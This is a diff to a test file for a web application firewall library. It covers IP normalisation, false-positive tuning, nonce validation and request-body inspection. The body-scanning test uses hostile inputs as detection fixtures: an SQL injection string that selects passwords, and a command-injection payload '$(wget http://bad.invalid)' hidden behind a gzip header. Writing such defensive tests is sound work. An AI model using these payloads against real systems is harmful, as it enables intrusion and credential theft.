@@ -12,6 +12,7 @@ import { createVirtualPatchEngine } from "../src/virtual-patch.js";
 import { createSharedIntelClient, sanitizeIntelSignal } from "../src/shared-intel.js";
 import { createIntelServer } from "../src/intel-server.js";
 import { createShield } from "../src/shield.js";
+import { createRequestFeatureScannerForRequest } from "../src/request-features.js";
 import { compileSecLang, executeSecLang } from "../scr/seclang/index.js";
 
 // Compiled phase jumps must preserve SecLang skipAfter and skip semantics.
@@ -60,6 +61,8 @@ import { compileSecLang, executeSecLang } from "../scr/seclang/index.js";
 // 1. Adaptive risk & cross-request behavioral correlation
 {
   assert.equal(normalizeIpBucket("2001:db8:abcd:0012::1", 64), "2001:0db8:abcd:0012::/64");
+  assert.equal(normalizeIpBucket("::ffff:198.51.100.23", 64), "198.51.100.23");
+  assert.equal(deriveClientIdentity("::ffff:198.51.100.23"), deriveClientIdentity("198.51.100.23"));
   assert.equal(normalizePathTemplate("/api/users/12345/profile"), "/api/users/:id/profile");
   assert.equal(normalizePathTemplate("/items/550e8400-e29b-41d4-a716-446655440000"), "/items/:uuid");
   assert.equal(
@@ -117,6 +120,21 @@ import { compileSecLang, executeSecLang } from "../scr/seclang/index.js";
   assert.ok(delta.length > 0);
   const peer = createAdaptiveRisk({ mode: "enforce", threshold: 10 });
   assert.ok(peer.mergeRemoteState(delta, 25_000) > 0);
+
+  const tuning = createAdaptiveRisk({
+    mode: "enforce",
+    threshold: 12,
+    actions: { observe: 5, rateLimit: 9, challenge: 14, block: 21, tempBan: 30 },
+  });
+  for (let i = 0; i < 50; i++) tuning.observe("198.51.100.88", "/safe", 50_000 + i * 100, { method: "GET" });
+  const beforeTune = tuning.getPolicy();
+  tuning.recordFalsePositive("198.51.100.88", 56_000);
+  tuning.recordFalsePositive("198.51.100.88", 56_001);
+  tuning.recordFalsePositive("198.51.100.88", 56_002);
+  const afterTune = tuning.getPolicy();
+  assert.equal(afterTune.threshold, beforeTune.threshold + 1);
+  for (const action of Object.keys(beforeTune.actions))
+    assert.equal(afterTune.actions[action], beforeTune.actions[action] + 1, `enforce ${action} cutoff follows false-positive tuning`);
 }
 
 // 2. Active security challenge (Web Crypto HMAC-SHA256, key rotation, replay protection)
@@ -131,6 +149,15 @@ import { compileSecLang, executeSecLang } from "../scr/seclang/index.js";
     ttlMs: 30_000,
     rateLimitMax: 5,
   });
+
+  const longNonce = await challenge.verifyApiSignature(new Request("https://example.com/api", {
+    headers: {
+      "x-edgeaegis-ts": String(Date.now()),
+      "x-edgeaegis-nonce": "x".repeat(129),
+      "x-edgeaegis-sig": "invalid",
+    },
+  }), new Uint8Array());
+  assert.equal(longNonce.reason, "invalid_nonce");
 
   const issued = await challenge.issueChallenge({
     identity: "198.51.100.5",
@@ -178,6 +205,29 @@ import { compileSecLang, executeSecLang } from "../scr/seclang/index.js";
   }, 2500);
   assert.equal(replay.valid, false);
   assert.equal(replay.reason, "replayed_nonce");
+}
+
+// Binary headers are only hints. Unknown bytes still get deep inspected, while
+// an actual binary magic prefix skips libinjection but retains high-confidence signatures.
+{
+  let deepCalls = 0;
+  const spoofed = createRequestFeatureScannerForRequest(new Request("https://example.com/upload", {
+    method: "POST",
+    headers: { "content-type": "application/octet-stream", "content-encoding": "gzip" },
+  }), { inspectInjectionText: () => { deepCalls++; return { sqli: { matched: true, fingerprint: "sql" } }; } });
+  spoofed.write(new TextEncoder().encode("1 UNION SELECT password FROM users"));
+  const spoofedResult = spoofed.finish();
+  assert.ok(spoofedResult.hits.some((hit) => hit.family === "sqli"));
+  assert.ok(deepCalls > 0, "unverified content headers cannot suppress deep inspection");
+
+  deepCalls = 0;
+  const binary = createRequestFeatureScannerForRequest(new Request("https://example.com/upload", {
+    method: "POST", headers: { "content-type": "application/octet-stream" },
+  }), { inspectInjectionText: () => { deepCalls++; return { sqli: { matched: true, fingerprint: "sql" } }; } });
+  binary.write(Uint8Array.from([0x1f, 0x8b, 0x08, 0, 0, 0, 0, 0, ...new TextEncoder().encode("$(wget http://bad.invalid) ")]));
+  const binaryResult = binary.finish();
+  assert.equal(deepCalls, 0, "confirmed binary signatures skip the expensive detector");
+  assert.ok(binaryResult.hits.some((hit) => hit.family === "rce"), "raw high-confidence signatures remain active for binary bodies");
 }
 
 // 3. CVE virtual patching (CRUD, verified gate, user>upstream priority, rollback)
